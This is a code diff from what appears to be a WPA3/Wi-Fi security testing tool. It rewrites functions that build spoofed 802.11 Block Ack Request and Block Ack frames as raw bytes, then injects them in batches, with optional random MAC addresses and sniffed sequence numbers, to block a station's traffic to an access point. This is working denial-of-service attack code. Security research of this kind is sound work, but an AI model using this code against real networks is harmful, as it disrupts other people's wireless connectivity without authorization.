@@ -18,7 +18,6 @@
 #include "attacks//mc_mitm/MonitorSocket.h"
 #include "attacks/components/setup_connections.h"
 #include "attacks/components/sniffer_helper.h"
-#include "attacks/mc_mitm/wifi_util.h"
 #include "config/RunStatus.h"
 #include "default.h"
 #include "ex_program/external_actors/ExternalConn.h"
@@ -38,68 +37,50 @@
 namespace wpa3_tester::bl0ck_attack {
 using namespace std;
 using namespace filesystem;
-using namespace Tins;
 using namespace chrono;
 using json = nlohmann::json;
-RadioTap get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint8_t fn, const uint16_t sn) {
-	//for some reason is dst first
-	Dot11BlockAckRequest bar(tins_mac(ap_mac), tins_mac(sta_mac)); //  STA(attacker) -> AP
-	bar.bar_control(0x0004); // Compressed BAR, TID=0 (matches paper payload \x04\x00)
-	bar.fragment_number(fn);
-	bar.start_sequence(sn);
-	//TODo change these to somthing more readable ( isn't same in BA?)
-	const vector<uint8_t> payload_data = { 0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0xff,
-		0x7f,
-		0x92,
-		0x08,
-		0x80 };
-	RadioTap rt{};
-	rt.tx_flags(radiotap::TX_NOACK | radiotap::TX_ORDER);
-	return rt / bar / RawPDU(payload_data);
+
+static frame_raw_t make_bar_or_ba_frame(
+	const uint8_t subtype, const MacAddr &ap_mac, const MacAddr &sta_mac,
+	const uint16_t fn, const uint16_t sn) {
+	const auto rt = radiotap::make_tx_inject_hdr(radiotap::TX_NOACK | radiotap::TX_ORDER);
+	const auto ssc = static_cast<uint16_t>((sn << 4) | (fn & 0x0F));
+	frame_raw_t raw;
+	raw.insert(raw.end(), rt.begin(), rt.end());
+	raw.push_back(dot11::make_fc0(dot11::TYPE_CTRL, subtype));
+	raw.push_back(0x00); // fc1
+	raw.push_back(0x00); raw.push_back(0x00); // duration
+	raw.insert(raw.end(), ap_mac.bytes.begin(), ap_mac.bytes.end());  // RA = AP
+	raw.insert(raw.end(), sta_mac.bytes.begin(), sta_mac.bytes.end()); // TA = STA
+	raw.push_back(0x04); raw.push_back(0x00); // BAR/BA Control = 0x0004 (compressed, TID=0)
+	raw.push_back(static_cast<uint8_t>(ssc)); raw.push_back(static_cast<uint8_t>(ssc >> 8));
+	return raw;
 }
-RadioTap get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
-	Dot11BlockAck ba(tins_mac(ap_mac), tins_mac(sta_mac)); // spoofed STA -> AP
-	ba.fragment_number(fn);  // intentionally non-zero
-	ba.start_sequence(sn);
-	ba.bar_control(0x0004); // Compressed BA, TID=0
-	const uint8_t bm[Dot11BlockAck::bitmap_size] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
-	ba.bitmap(bm);
-	// extra padding matching paper listing 1.2 payload (same as BAR)
-	const vector<uint8_t> padding = {
+
+frame_raw_t get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint8_t fn, const uint16_t sn) {
+	static constexpr array<uint8_t, 32> payload = {
 		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
 		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-		0xff, 0xff, 0xff, 0xff, 0x7f, 0x92, 0x08, 0x80 };
-	RadioTap rt{};
-	rt.tx_flags(radiotap::TX_NOACK | radiotap::TX_ORDER);
-	return rt / ba / RawPDU(padding);
+		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
+		0xff, 0xff, 0xff, 0xff, 0x7f, 0x92, 0x08, 0x80,
+	};
+	auto raw = make_bar_or_ba_frame(dot11::CTRL_BAR, ap_mac, sta_mac, fn, sn);
+	raw.insert(raw.end(), payload.begin(), payload.end());
+	return raw;
 }
+
+frame_raw_t get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
+	static constexpr array<uint8_t, 24> padding = {
+		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
+		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
+		0xff, 0xff, 0xff, 0xff, 0x7f, 0x92, 0x08, 0x80,
+	};
+	auto raw = make_bar_or_ba_frame(dot11::CTRL_BA, ap_mac, sta_mac, fn, sn);
+	raw.insert(raw.end(), 8, 0xFF); // bitmap: 8 bytes all 0xFF
+	raw.insert(raw.end(), padding.begin(), padding.end());
+	return raw;
+}
+
 static constexpr uint16_t BAR_SN_ADVANCE = 16;
 struct BARSContext {
 	atomic<uint16_t> current_sn{ 0 };
@@ -113,10 +94,10 @@ static void bars_sniffer_thread(
 	const string filter = "wlan type data subtype qos-data and wlan addr1 " + dst_mac.to_string();
 	components::poll_sniffer<monostate>(
 		nullptr,
-		chrono::duration_cast<chrono::milliseconds>(seconds(timeout_sec)),
+		chrono::duration_cast<milliseconds>(seconds(timeout_sec)),
 		[&](const frame_raw_t &raw) -> optional<monostate> {
 			if(ctx.stop.load()) return monostate{};
-			const uint16_t rt_len = wpa3_tester::radiotap::get_rt_len(raw);
+			const uint16_t rt_len = radiotap::get_rt_len(raw);
 			const auto *qos = dot11::parse_qos_data(raw, rt_len);
 			if(!qos) return nullopt;
 			const uint16_t sn = (qos->seq_num() + BAR_SN_ADVANCE) % dot11::SEQ_NUM_MOD;
@@ -163,7 +144,7 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 	const auto end_time = steady_clock::now() + seconds(duration_sec);
 	while(steady_clock::now() < end_time) {
 		const MacAddr sta_hw = is_random ? hw_capabilities::rand_mac() : sta_mac;
-		RadioTap frame;
+		frame_raw_t frame;
 		if(attack_type == "BAR") {
 			frame = get_BAR_frame(ap_mac, sta_hw);
 		} else if(attack_type == "BA") {
@@ -171,11 +152,10 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 		} else {
 			frame = get_BAR_frame(ap_mac, sta_hw, bars_ctx.current_fn.load(), bars_ctx.current_sn.load());
 		}
-		const auto bytes = frame.serialize();
 		log(LogLevel::DEBUG, "Sending batch {}", iteration);
 		for(int i = 0; i < frame_in_batch; ++i)
 			sendto(
-				fd, bytes.data(), bytes.size(), MSG_DONTWAIT, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+				fd, frame.data(), frame.size(), MSG_DONTWAIT, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
 		interruptible_sleep(milliseconds(ms_interval));
 		iteration++;
 	}
